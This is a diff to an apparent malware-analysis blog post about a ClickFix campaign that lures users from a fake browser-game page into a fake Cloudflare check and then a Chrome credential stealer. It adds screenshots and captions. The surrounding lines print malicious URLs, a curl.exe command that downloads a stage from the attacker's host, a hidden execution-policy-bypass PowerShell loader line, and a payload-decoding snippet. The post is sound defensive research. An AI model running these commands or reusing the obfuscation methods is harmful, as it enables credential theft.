@@ -59,6 +59,14 @@ It talks to [https://tophelmetcams.com/nfront.php](https://tophelmetcams.com/nfr
 4. Pressing **Play** sent me through an ad chain that ended on [https://rtlevd.otakuprofitlab.pics/?nXMy350DoXZl6TmP3UWTecsB7u](https://rtlevd.otakuprofitlab.pics/?nXMy350DoXZl6TmP3UWTecsB7u "unsafe: fake Cloudflare check that copies a malicious command to your clipboard. Do not paste anything it gives you"), a fake Cloudflare check. The page had already copied a command to my clipboard and told me to "verify" with **Win+R → Ctrl+V → Enter**.
 5. I didn't. I kept the page open (that ended up mattering, see "Mistake 2") and started pulling the payloads.
 
+![PlayTab's GTA 5 page with a 'One ad and you're in' popup](/images/blog/clickfix-gta-v-chrome-stealer/playtab.png)
+
+*The "GTA 5 in your browser" page. Press Play, "watch the ad", and you're on your way to the fake Cloudflare check.*
+
+![Fake Cloudflare human verification asking for Win+X, I, Ctrl+V, Enter](/images/blog/clickfix-gta-v-chrome-stealer/fake-cloudflare.png)
+
+*Not the exact page I got. That one's gone now, so this is a similar one from another ClickFix campaign. Same idea, this variant just goes through Win+X → Terminal instead of Win+R.*
+
 This is **ClickFix**. The victim runs the attacker's code by themselves. No exploit, no download prompt, nothing for the browser to scan. Everything after that runs as `cmd.exe` and `powershell.exe` under `explorer.exe`.
 
 ## Stage 0: the clipboard one-liner
@@ -94,6 +102,10 @@ curl.exe -L "http://1566454806/671?uVZCn5" -o S506.ps1.bin
 
 (Same decimal-IP form and curl User-Agent as a real victim would send.)
 
+![PowerShell in the VM downloading with48.txt and S506.ps1 with curl.exe](/images/blog/clickfix-gta-v-chrome-stealer/gathering-files-inside-vm.png)
+
+*Pulling both stages inside the VM with a fresh token. `with48.txt` is 50 bytes, `S506.ps1` is 454,469. On the right, the start of the word soup.*
+
 ## Stages 1–2: the PowerShell loader
 
 **`with48.txt`** is one line: `powershell.exe -w h -nop -ep bypass -File S506.ps1`. Hidden window, no profile, execution policy bypassed.
@@ -112,6 +124,10 @@ key = "paintedness retropulmonary … pseudobenthonic".split()
 stage2 = bytes.fromhex("".join("%x" % key.index(w) for w in blob.split()))
 ```
 
+![S506.ps1 opened in a text editor, a wall of English words](/images/blog/clickfix-gta-v-chrome-stealer/S506.ps1.png)
+
+*`S506.ps1` in a text editor. 454 KB of `hagiographic waterboard starkness reburden`. Totally normal PowerShell.*
+
 The 20 KB inner script does this:
 1. Declares Win32 APIs in an `Add-Type` class `TR1991`.
 2. Hides the console with `ShowWindow(GetAncestor(GetConsoleWindow(), GA_ROOT), 0)`. The `GA_ROOT` part handles the case where the console lives inside Windows Terminal.
@@ -124,6 +140,10 @@ There's also a decoy. The script pops a borderless WPF window titled **"CloudTru
 ## The IDA detour
 
 I loaded `w46j.bba` into IDA as raw x64 and got nothing but random `dq` values. My first thought was *"most obfuscated malware I've ever seen."* Bro, it wasn't. It was **ciphertext**. The size should've told me right away: 8,336,496 = 16 + 521,030 × 16, which is exactly an IV plus whole AES blocks.
+
+![IDA showing w46j.bba as nothing but dq values](/images/blog/clickfix-gta-v-chrome-stealer/ida.png)
+
+*"Most obfuscated malware I've ever seen." Nope, just AES.*
 
 > [!TIP]
 > Check entropy and whether the size fits a format *before* you start reversing. Ciphertext and packed code look exactly the same in a disassembler.
@@ -162,6 +182,26 @@ Over the first 2 MB of `.text`, about one instruction in eight is a `jmp`. The o
 - **junk instructions** (`mov r11, r11`, `xchg r10, r10`, `xor eax, 0`)
 - **constants built at runtime** with XOR
 - a deliberate **CPU-burn loop** that rebuilds a CRC table on every single call. Costs milliseconds on real hardware and minutes in an emulator.
+
+![IDA text view of sub_140001680 full of junk instructions and jumps](/images/blog/clickfix-gta-v-chrome-stealer/0x140001680.png)
+
+*`sub_140001680`. `xchg r10, r10`, `add rax, 0`, a jmp every few lines. All of it to XOR two 64-bit constants together, rotate by 21 and write `0x6C6C642E` plus a zero byte. That's `.dll`. That's the whole function.*
+
+![IDA text view of sub_140051F80 with dead stores and junk moves](/images/blog/clickfix-gta-v-chrome-stealer/0x140051F80.png)
+
+*Same thing in `sub_140051F80`: values stored and read straight back for nothing, `mov rbx, rbx`, `mov rdi, rdi`, then a jump somewhere else.*
+
+![Start of sub_1400F77A0 storing random constants](/images/blog/clickfix-gta-v-chrome-stealer/0x1400F77A0.png)
+
+*Start of `sub_1400F77A0`. Random constants going on and off the stack...*
+
+![Hex-Rays output of sub_1400F77A0 as a long list of constant assignments](/images/blog/clickfix-gta-v-chrome-stealer/0x1400F77A0-decompilation.png)
+
+*...and the decompiler's take on it: the junk folds away and it's just filling a table with constants that get XOR-decoded later.*
+
+![Hex-Rays output of sub_14005AC30, hundreds of calls with offsets](/images/blog/clickfix-gta-v-chrome-stealer/0x14005AC30.png)
+
+*`sub_14005AC30`, the biggest function in the binary (51 KB, 1,536 basic blocks). Line 1,496 and it's still going.*
 
 ### Emulating it, and catching the key at the API boundary
 
